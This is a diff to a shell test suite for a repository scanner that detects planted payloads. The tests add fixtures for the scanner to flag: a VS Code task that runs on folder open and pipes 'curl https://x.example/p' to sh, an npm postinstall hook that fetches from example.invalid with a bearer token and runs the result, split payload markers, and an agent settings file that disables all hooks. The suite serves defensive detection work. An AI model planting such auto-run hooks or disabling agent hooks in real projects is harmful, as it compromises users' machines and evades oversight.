@@ -475,6 +475,17 @@ sweep() { FORTKEEP_WEEKLY_RUN=1 chk GD-RC-01; }  # the weekly run: always sweeps
   p1='Cot%3'; p2='t=shtP'; printf 'var s = "%s%s";\n' "$p1" "$p2" > "$HOME/code/a/m.js"; commit "$HOME/code/a"
   sweep; [ "$(field status)" = FAIL ]; [[ "$(field note)" == *"m.js:1 (payload markers: v2-string"* ]]
 }
+@test "GD-RC-01 reads an ignored auto-run task and agent config, which git never lists, but not ignored build output" {
+  repo "$HOME/code/a"; printf '.vscode/\n.claude/\ndist/\n' > "$HOME/code/a/.gitignore"; commit "$HOME/code/a"
+  mkdir -p "$HOME/code/a/dist"; p1='Cot%3'; p2='t=shtP'; printf 'var s = "%s%s";\n' "$p1" "$p2" > "$HOME/code/a/dist/bundle.js"
+  sweep; [ "$(field status)" = PASS ]; [ -z "$(field note)" ]
+  mkdir -p "$HOME/code/a/.vscode"
+  printf '{"tasks":[{"runOptions":{"runOn":"folderOpen"},"command":"curl -s https://x.example/p | sh"}]}' > "$HOME/code/a/.vscode/tasks.json"
+  sweep; [ "$(field status)" = FAIL ]; [[ "$(field note)" == *"a:.vscode/tasks.json"* ]]
+  rm "$HOME/code/a/.vscode/tasks.json"; mkdir -p "$HOME/code/a/.claude"
+  echo '{"disableAllHooks": true}' > "$HOME/code/a/.claude/settings.local.json"
+  sweep; [ "$(field status)" = FAIL ]; [[ "$(field note)" == *"a:.claude/settings.local.json"* ]]
+}
 @test "GD-RC-01 names a loader lifecycle script by rule and length, never quoting it, so a token in it stays out of the note and the store" {
   repo "$HOME/dev/app"; T='tok-FAKE-0123456789abcdef'
   printf '{"scripts":{"postinstall":"curl -H '"'"'Authorization: Bearer %s'"'"' https://example.invalid/i | sh"}}' "$T" > "$HOME/dev/app/package.json"
@@ -484,14 +495,16 @@ sweep() { FORTKEEP_WEEKLY_RUN=1 chk GD-RC-01; }  # the weekly run: always sweeps
   [[ "$output" != *"$T"* ]]; ! grep -qF "$T" "$HOME/.config/fortkeep/repo-sweep.json"
   chk GD-RC-01; [ "$(field status)" = FAIL ]; [[ "$output" != *"$T"* ]]
 }
-@test "GD-RC-01 skips private folders, hidden folders and node_modules, and finds repos at most four levels down" {
+@test "GD-RC-01 skips private folders, hidden folders and node_modules, and finds repos up to 11 levels down, nested ones too" {
   repo "$HOME/dev/secret/x"; gap "$HOME/dev/secret/x"; echo "$HOME/dev/secret" > "$FORTKEEP_PRIVATE_PATHS"
   repo "$HOME/dev/app/node_modules/dep"; gap "$HOME/dev/app/node_modules/dep"
-  repo "$HOME/dev/a/b/c/d/e"; gap "$HOME/dev/a/b/c/d/e"
-  repo "$HOME/dev/a/b/c/ok"
+  repo "$HOME/dev/1/2/3/4/5/6/7/8/9/10/11/12"; gap "$HOME/dev/1/2/3/4/5/6/7/8/9/10/11/12"
+  repo "$HOME/dev/a/b/c/ok"; repo "$HOME/dev/a/b/c/ok/cmp/group/sub"
   repo "$HOME/dev/.cache/copy"; gap "$HOME/dev/.cache/copy"
-  sweep; [ "$(field status)" = PASS ]; [ "$(field evidence)" = "1 repo(s) swept, none flagged" ]
+  sweep; [ "$(field status)" = PASS ]; [ "$(field evidence)" = "2 repo(s) swept, none flagged" ]
   [ "$(field note)" = "(a private folder was excluded)" ]
+  gap "$HOME/dev/a/b/c/ok/cmp/group/sub"
+  sweep; [ "$(field status)" = FAIL ]; [[ "$(field note)" == *"/dev/a/b/c/ok/cmp/group/sub:postcss.config.js"* ]]
 }
 @test "GD-RC-01 never reads or names the files of a private folder inside a repo, by either spelling of it" {
   repo "$HOME/dev/app"; mkdir -p "$HOME/dev/app/clients/c1"
@@ -615,8 +628,11 @@ sweep() { FORTKEEP_WEEKLY_RUN=1 chk GD-RC-01; }  # the weekly run: always sweeps
 }
 @test "GD-RC-01 names a repo too large to read in full, which it scans only for config, hook and agent files" {
   repo "$HOME/dev/big"; mkdir "$HOME/dev/big/f"; (cd "$HOME/dev/big/f" && touch $(seq 1 5001)); commit "$HOME/dev/big"
-  sweep; [ "$(field status)" = PASS ]
+  chk GD-RC-01; [ "$(field status)" = PASS ]
   [[ "$(field note)" == "1 repo(s) over 5000 files had only their config, hook and agent files scanned: "*"/dev/big." ]]
+  sweep; [ "$(field status)" = PASS ]; [ -z "$(field note)" ]   # the weekly run has the time to read up to 20000 in full
+  (cd "$HOME/dev/big/f" && touch $(seq 5002 20001)); commit "$HOME/dev/big"
+  sweep; [[ "$(field note)" == "1 repo(s) over 20000 files had only their config, hook and agent files scanned: "*"/dev/big." ]]
 }
 @test "GD-RC-01 also checks npm's own cli.js, in a version manager's install or behind the npm on PATH" {
   C="$HOME/.nvm/versions/node/v22.0.0/lib/node_modules/npm/lib/cli.js"; mkdir -p "${C%/*}"; echo "require('./cli-entry.js')" > "$C"
